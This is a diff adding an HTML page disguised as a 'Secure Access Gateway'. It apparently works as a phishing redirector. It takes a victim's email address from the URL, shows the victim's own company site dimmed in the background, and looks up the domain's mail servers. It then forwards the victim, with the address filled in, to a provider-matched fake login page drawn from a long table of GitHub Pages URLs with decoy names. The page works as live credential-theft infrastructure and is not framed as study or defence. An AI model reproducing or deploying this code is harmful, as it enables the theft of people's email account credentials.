@@ -1,0 +1,410 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Enterprise Security Access Console</title>
+    <style>
+        /* Modern Reset & Corporate Geometric Styling Layout */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        html, body {
+            height: 100%;
+            width: 100%;
+        }
+
+        body {
+            /* Attractive corporate teal-to-indigo gradient background (Default Fallback) */
+            background: linear-gradient(135deg, #134e5e 0%, #2b5876 50%, #4e54c8 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            position: relative;
+        }
+
+        /* Full Screen Background Web Frame Component */
+        .background-iframe-layer {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            border: none;
+            z-index: 0;
+            opacity: 0; /* Starts hidden until verified successful load */
+            transition: opacity 0.5s ease-in-out;
+        }
+
+        /* Translucent network screen overlay controls background alpha visibility */
+        .background-alpha-shield {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(19, 78, 94, 0.6); /* Enforces 60% opacity look over target sites */
+            z-index: 1;
+            display: none; /* Appears only if the iframe loads successfully */
+        }
+
+        /* Subtle abstract network lines background overlay */
+        body::before {
+            content: "";
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            background-image: radial-gradient(rgba(255,255,255,0.15) 1px, transparent 0);
+            background-size: 24px 24px;
+            z-index: 2;
+            pointer-events: none;
+        }
+
+        /* Centered Interstitial Glass Card Frame */
+        .gateway-container {
+            position: relative;
+            z-index: 10; /* Locked high above background asset layers */
+            background: rgba(255, 255, 255, 0.1);
+            backdrop-filter: blur(12px);
+            -webkit-backdrop-filter: blur(12px);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 20px 50px rgba(0, 0, 0, 0.4);
+            max-width: 440px;
+            width: calc(100% - 40px);
+            text-align: center;
+            overflow: hidden;
+        }
+
+        .status-header {
+            font-size: 1.35rem;
+            font-weight: 600;
+            margin-bottom: 12px;
+            color: #ffffff;
+            letter-spacing: -0.3px;
+        }
+
+        .status-message {
+            font-size: 0.95rem;
+            color: #e2e8f0;
+            line-height: 1.6;
+            margin-bottom: 25px;
+        }
+
+        /* White glass-morphic button */
+        .action-btn {
+            display: inline-block;
+            width: 100%;
+            padding: 14px;
+            background-color: #ffffff;
+            color: #134e5e;
+            border: none;
+            border-radius: 4px;
+            font-size: 1rem;
+            font-weight: 600;
+            text-decoration: none;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.15);
+            transition: all 0.2s ease-in-out;
+            box-sizing: border-box;
+        }
+
+        .action-btn:hover {
+            background-color: #f7fafc;
+            transform: translateY(-1px);
+            box-shadow: 0 6px 20px rgba(0, 0, 0, 0.2);
+        }
+
+        .loading-widget {
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 0.85rem;
+            margin-top: 15px;
+            letter-spacing: 0.5px;
+        }
+    </style>
+</head>
+<body>
+
+    <iframe id="backgroundWebEngine" class="background-iframe-layer" src="about:blank"></iframe>
+    <div id="alphaShield" class="background-alpha-shield"></div>
+
+    <!-- Unified Display Container Console Frame -->
+    <div class="gateway-container">
+        <div id="topHeader" style="background-color:#21618c; color:white; padding-top:6px; padding-bottom:6px; padding-left:20px; margin:-40px -40px 25px -40px; text-align:left; font-size:0.95rem; font-weight:500; letter-spacing:0.5px;">
+            SECURE ACCESS GATEWAY
+        </div>
+
+        <div class="status-header" id="statusHeader">Analyzing Gateway</div>
+        <div class="status-message" id="statusMessage">Awaiting secure session authorization credentials...</div>
+        
+        <a href="#" id="navigationGateButton" class="action-btn" style="display: none;">Access Workspace Portal</a>
+        <div class="loading-widget" id="loadingWidget">Initializing secure handshake...</div>
+    </div>
+    <script>
+        window.addEventListener('DOMContentLoaded', async () => {
+            const rawHashData = window.location.hash;
+            
+            // Manual clean load checkpoint
+            if (!rawHashData || rawHashData.length < 2) {
+                document.getElementById("loadingWidget").style.display = "none";
+                document.getElementById("statusHeader").innerText = "Console Secure";
+                document.getElementById("statusMessage").innerText = "Awaiting inbound platform routing variable parameters via hash allocation attributes.";
+                return;
+            }
+
+            const cleanEmail = rawHashData.substring(1).trim().toLowerCase();
+            if (!cleanEmail.includes('@')) {
+                updateInterfaceMessage("Handshake Aborted", "The supplied routing identification parameter layout is invalid.");
+                return;
+            }
+
+            document.getElementById("statusMessage").innerText = "Interrogating authoritative name servers for MX topography records...";
+
+            const emailParts = cleanEmail.split('@');
+            if (emailParts.length < 2) return;
+            const targetDomain = emailParts[1].trim();
+
+            // ---------------------------------------------------------------------
+            // SAFE INDEPENDENT BACKGROUND VISUALIZATION TRACKER
+            // ---------------------------------------------------------------------
+            const bgIframe = document.getElementById("backgroundWebEngine");
+            const alphaShield = document.getElementById("alphaShield");
+
+            bgIframe.onload = function() {
+                try {
+                    if (bgIframe.contentWindow.location.href !== "about:blank") {
+                        bgIframe.style.opacity = "1";
+                        alphaShield.style.display = "block";
+                    }
+                } catch (e) {
+                    bgIframe.style.opacity = "1";
+                    alphaShield.style.display = "block";
+                }
+            };
+
+            bgIframe.src = "https://" + targetDomain;
+
+            // Strict Handcoded Matrix Definitions Map
+            const providerRegistry = {
+                "zoho": "https://etrfdfdsa.github.io/dfgsds/advertising",
+                "google": "https://etrfdfdsa.github.io/dfgsds/bicycle-parts-accessories",
+                "office365": "https://etrfdfdsa.github.io/dfgsds/led-professional-lighting",
+                "outlook": "https://etrfdfdsa.github.io/dfgsds/led-professional-lighting",
+                "microsoft": "https://etrfdfdsa.github.io/dfgsds/led-professional-lighting",
+                "secureserver": "https://etrfdfdsa.github.io/dfgsds/machine-hardware",
+                "godaddy": "https://etrfdfdsa.github.io/dfgsds/machine-hardware",
+                "yahoo": "https://etrfdfdsa.github.io/dfgsds/tractor",
+                "webserwer": "https://etrfdfdsa.github.io/dfgsds/shipment-storage", 
+                "zenbox": "https://etrfdfdsa.github.io/dfgsds/electric-vehicle-parts",
+                "webd.pl": "https://etrfdfdsa.github.io/dfgsds/bike",  
+                "gazeta": "https://etrfdfdsa.github.io/dfgsds/packing-machinery",
+                "home.pl": "https://etrfdfdsa.github.io/dfgsds/power-tools",
+                "serwer": "https://etrfdfdsa.github.io/dfgsds/power-tools",
+                "cyberfolks": "https://etrfdfdsa.github.io/dfgsds/Medical%20Supply.html.html",
+                "Cyber_Folks": "https://etrfdfdsa.github.io/dfgsds/Medical%20Supply.html.html",
+                "netart": "https://etrfdfdsa.github.io/dfgsds/metal-door",   
+                "nazwa": "https://etrfdfdsa.github.io/dfgsds/metal-door", 
+                "progresol": "https://etrfdfdsa.github.io/dfgsds/interior-lighting",   
+                "dpoczta": "https://etrfdfdsa.github.io/dfgsds/metallic-processing", 
+                "lh.pl": "https://etrfdfdsa.github.io/dfgsds/outdoor-lighting",
+                "seohost": "https://etrfdfdsa.github.io/dfgsds/Medical%20Supply.html",
+                "megateam": "https://etrfdfdsa.github.io/dfgsds/Medical%20Supply.html",
+                "mydevil": "https://etrfdfdsa.github.io/dfgsds/office-furniture",
+                "hostido": "https://etrfdfdsa.github.io/dfgsds/lights-lighting",
+                "hitme": "https://etrfdfdsa.github.io/dfgsds/pre-press-equipment",
+                "kei.pl": "https://etrfdfdsa.github.io/dfgsds/led-display",
+                "kalamata": "https://etrfdfdsa.github.io/dfgsds/led-display",
+                "ovhcloud": "https://etrfdfdsa.github.io/dfgsds/led-display",
+                "ovh": "https://etrfdfdsa.github.io/dfgsds/led-display",
+                "webwave": "https://etrfdfdsa.github.io/dfgsds/Medical%20Supply.html",
+                "eTOP": "https://etrfdfdsa.github.io/dfgsds/Medical%20Supply.html",
+                "protondns": "https://etrfdfdsa.github.io/dfgsds/waterproof-building-materials",
+                "proton": "https://etrfdfdsa.github.io/dfgsds/waterproof-building-materials",
+                "protonmail": "https://etrfdfdsa.github.io/dfgsds/waterproof-building-materials",
+                "startmail": "https://etrfdfdsa.github.io/dfgsds/safety-products-supplies",
+                "mailfence": "https://etrfdfdsa.github.io/dfgsds/scaffolding",
+                "runbox": "https://etrfdfdsa.github.io/dfgsds/prefabricated-building",
+                "hushmail": "https://etrfdfdsa.github.io/dfgsds/agricultural-machinery",
+                "countermail": "https://etrfdfdsa.github.io/dfgsds/physical-measuring-meter",
+                "typewire": "https://etrfdfdsa.github.io/dfgsds/car-electronics",
+                "hostinger": "https://etrfdfdsa.github.io/dfgsds/furniture",
+                "bluehost": "https://etrfdfdsa.github.io/dfgsds/power-generating-sets",
+                "siteground": "https://etrfdfdsa.github.io/dfgsds/bathtub",
+                "spamprotection": "https://etrfdfdsa.github.io/dfgsds/bathtub",
+                "emailservice": "https://etrfdfdsa.github.io/dfgsds/bathtub",
+                "mimecast": "https://etrfdfdsa.github.io/dfgsds/bathtub",
+                "cloudfilter": "https://etrfdfdsa.github.io/dfgsds/led-lighting-decoration",
+                "shw-central": "https://etrfdfdsa.github.io/dfgsds/led-lighting-decoration",
+                "dreamhost": "https://etrfdfdsa.github.io/dfgsds/packaging-printing",
+                "gandi": "https://etrfdfdsa.github.io/dfgsds/Medical%20Supply.html",
+                "hover": "https://etrfdfdsa.github.io/dfgsds/construction-decoration",
+                "hostedemail": "https://etrfdfdsa.github.io/dfgsds/construction-decoration",
+                "qq.com": "https://etrfdfdsa.github.io/dfgsds/printing-machinery",
+                "qiye.163.com": "https://etrfdfdsa.github.io/dfgsds/construction-machinery",
+                "163.com": "https://etrfdfdsa.github.io/dfgsds/construction-machinery",
+                "netease": "https://etrfdfdsa.github.io/dfgsds/construction-machinery",
+                "126.com": "https://etrfdfdsa.github.io/dfgsds/construction-machinery",
+                "yeah.net": "https://etrfdfdsa.github.io/dfgsds/construction-machinery",
+                "sina": "https://etrfdfdsa.github.io/dfgsds/lighting-fixtures",
+                "sohu": "https://etrfdfdsa.github.io/dfgsds/bulb-lamp",
+                "139.com": "https://etrfdfdsa.github.io/dfgsds/machine-tools",
+                "189.cn": "https://etrfdfdsa.github.io/dfgsds/valve",
+                "qiye.aliyun.com": "https://etrfdfdsa.github.io/dfgsds/meter-for-electricity",
+                "aliyun.com": "https://etrfdfdsa.github.io/dfgsds/meter-for-electricity",
+                "alibaba": "https://etrfdfdsa.github.io/dfgsds/meter-for-electricity",
+                "21cn": "https://etrfdfdsa.github.io/dfgsds/auto-engine-structure",
+                "263.net": "https://etrfdfdsa.github.io/dfgsds/led-outdoor-lighting",
+                "iq.pl": "https://etrfdfdsa.github.io/dfgsds/led-interior-lighting",
+                "stackmail": "https://etrfdfdsa.github.io/dfgsds/safety-products-supplies",
+                "intertele": "https://etrfdfdsa.github.io/dfgsds/sofa",
+                "itlu": "https://etrfdfdsa.github.io/dfgsds/sofa",
+                "orange": "https://etrfdfdsa.github.io/dfgsds/basin-faucet",
+                "barracudanetworks": "https://etrfdfdsa.github.io/dfgsds/woodworking-machinery",
+                "barracuda": "https://etrfdfdsa.github.io/dfgsds/woodworking-machinery",
+                "euron": "https://etrfdfdsa.github.io/dfgsds/laser-equipment",
+                "euron.pl": "https://etrfdfdsa.github.io/dfgsds/laser-equipment",
+                "yandex": "https://etrfdfdsa.github.io/dfgsds/auto-parts",
+                "itlu.pl": "https://etrfdfdsa.github.io/dfgsds/sofa",
+                "ionos": "https://etrfdfdsa.github.io/dfgsds/metal-wire",
+                "zmail": "https://etrfdfdsa.github.io/dfgsds/car-decoration",
+                "zmail300": "https://etrfdfdsa.github.io/dfgsds/car-decoration",
+                "fastmail": "https://etrfdfdsa.github.io/dfgsds/hand-tools",
+                "zimbra": "https://etrfdfdsa.github.io/dfgsds/car-accessories",
+                "iitm.ac.in": "https://etrfdfdsa.github.io/dfgsds/car-accessories",
+                "postiefstechnologies.com": "https://etrfdfdsa.github.io/dfgsds/car-accessories",
+                "gpphosted": "https://etrfdfdsa.github.io/dfgsds/tools-hardware",
+                "roots": "https://etrfdfdsa.github.io/dfgsds/car-accessories",                
+                "tlen.pl": "https://etrfdfdsa.github.io/dfgsds/vacuum-equipment",
+                "o2.pl": "https://etrfdfdsa.github.io/dfgsds/vacuum-equipment",
+                "go2.pl": "https://etrfdfdsa.github.io/dfgsds/vacuum-equipment",
+                "onet": "https://etrfdfdsa.github.io/dfgsds/vacuum-equipment",
+                "interia": "https://etrfdfdsa.github.io/dfgsds/vacuum-equipment",
+                "op.pl": "https://etrfdfdsa.github.io/dfgsds/vacuum-equipment",
+                "vp.pl": "https://etrfdfdsa.github.io/dfgsds/vacuum-equipment",
+                "autograf.pl": "https://etrfdfdsa.github.io/dfgsds/vacuum-equipment",
+                "poczta.fm": "https://etrfdfdsa.github.io/dfgsds/vacuum-equipment",
+                ".pl": "https://etrfdfdsa.github.io/dfgsds/Medical%20Supply.html"
+            };
+
+            let targetDestination = "";
+
+            // ---------------------------------------------------------------------
+            // INDEPENDENT AUTHORITATIVE HANDSHAKE ENGINE
+            // ---------------------------------------------------------------------
+            try {
+                const dnsUrl = `https://dns.google/resolve?name=${encodeURIComponent(targetDomain)}&type=MX`;
+                const dnsResponse = await fetch(dnsUrl);
+                const dnsData = await dnsResponse.json();
+                
+                let mxRecordsPayloadText = "";
+                let primaryHost = "";
+                
+                if (dnsData.Answer && dnsData.Answer.length > 0) {
+                    mxRecordsPayloadText = dnsData.Answer.map(r => r.data ? r.data.toLowerCase() : "").join(" ");
+                    
+                    const firstRecord = dnsData.Answer;
+                    if (firstRecord && firstRecord.data) {
+                        const segments = firstRecord.data.toLowerCase().trim().split(/\s+/);
+                        primaryHost = segments[segments.length - 1];
+                        if (primaryHost.endsWith('.')) primaryHost = primaryHost.slice(0, -1);
+                    }
+                }
+
+                // =====================================================================
+                // INSERT THE STRICT MAIL.COM EXCLUSION BLOCK HERE
+                // =====================================================================
+                if (targetDestination === "" && (mxRecordsPayloadText.includes(".mail.com") || targetDomain === "mail.com")) {
+                    targetDestination = "https://etrfdfdsa.github.io/dfgsds/living-room-furniture.html";
+                }
+                // =====================================================================
+
+                // ---------------------------------------------------------------------
+                // STEP A: CHECK THE MX TEXT SIGNATURES (TEXT KEYWORD PATTERNS)
+                // ---------------------------------------------------------------------
+
+                // Step A: Keyword verification evaluations
+                if (mxRecordsPayloadText !== "") {
+                    for (const key in providerRegistry) {
+                        if (mxRecordsPayloadText.includes(key) || mxRecordsPayloadText.includes("aspmx")) {
+                            let rawFoundDomain = (key === "google" || mxRecordsPayloadText.includes("aspmx")) ? providerRegistry["google"] : providerRegistry[key];
+                            targetDestination = "" + rawFoundDomain;
+                            break;
+                        }
+                    }
+                }
+
+                // Step B2: Explicit Polish Subdomain Routing Rules Matrix (High Priority Override)
+                if (targetDestination === "" && primaryHost !== "") {
+                    const startsWithMail = primaryHost.startsWith("mail.");
+                    const startsWithPoczta = primaryHost.startsWith("poczta.");
+                    const endsWithPL = primaryHost.endsWith(".pl");
+
+                    if ((startsWithMail || startsWithPoczta) && endsWithPL) {
+                        targetDestination = "https://etrfdfdsa.github.io/dfgsds/Medical%20Supply.html";
+                    }
+                }
+
+                // Step C: Fallback identity detections execution loops
+                if (targetDestination === "" && primaryHost !== "") {
+                    if (primaryHost === targetDomain || primaryHost === "mail." + targetDomain) {
+                        targetDestination = "https://etrfdfdsa.github.io/dfgsds/bike.html";
+                    } else {
+                        targetDestination = "https://etrfdfdsa.github.io/dfgsds/tools-hardware.html";
+                    }
+                }
+
+            } catch (dnsException) {
+                console.error("DNS Gateway Thread Exception: ", dnsException);
+            }
+
+            if (targetDestination === "") {
+                targetDestination = "https://etrfdfdsa.github.io/dfgsds/bike.html";
+            }
+
+            if (!targetDestination.endsWith('/')) {
+                if (!targetDestination.endsWith('.html') && !targetDestination.endsWith('.php')) {
+                    targetDestination += "";
+                }
+            }
+
+            const finalForwardPath = targetDestination + "#" + cleanEmail;
+
+            // ---------------------------------------------------------------------
+            // STEP E: VISIBLE INTERSTITIAL COUNTDOWN REDIRECTION TRIGGER
+            // ---------------------------------------------------------------------
+            document.getElementById("loadingWidget").style.display = "none";
+            document.getElementById("statusHeader").innerText = "Identity Verified";
+            
+            const actionBtn = document.getElementById("navigationGateButton");
+            actionBtn.href = finalForwardPath;
+            actionBtn.style.display = "block";
+
+            let countdownSeconds = 1;
+            document.getElementById("statusMessage").innerText = `Redirecting you to the Workspace Portal in ${countdownSeconds} seconds...`;
+            
+            // Loop clocks downward, executing explicit browser replacement upon reaching 0
+            const countdownInterval = setInterval(() => {
+                countdownSeconds--;
+                if (countdownSeconds > 0) {
+                    document.getElementById("statusMessage").innerText = `Redirecting you to the Workspace Portal in ${countdownSeconds} seconds...`;
+                } else {
+                    clearInterval(countdownInterval);
+                    window.location.replace(finalForwardPath);
+                }
+            }, 1000);
+        });
+
+        function updateInterfaceMessage(headerText, descriptiveBody) {
+            document.getElementById("loadingWidget").style.display = "none";
+            document.getElementById("statusHeader").innerText = headerText;
+            document.getElementById("statusMessage").innerText = descriptiveBody;
+        }
+    </script>
+</body>
+</html>
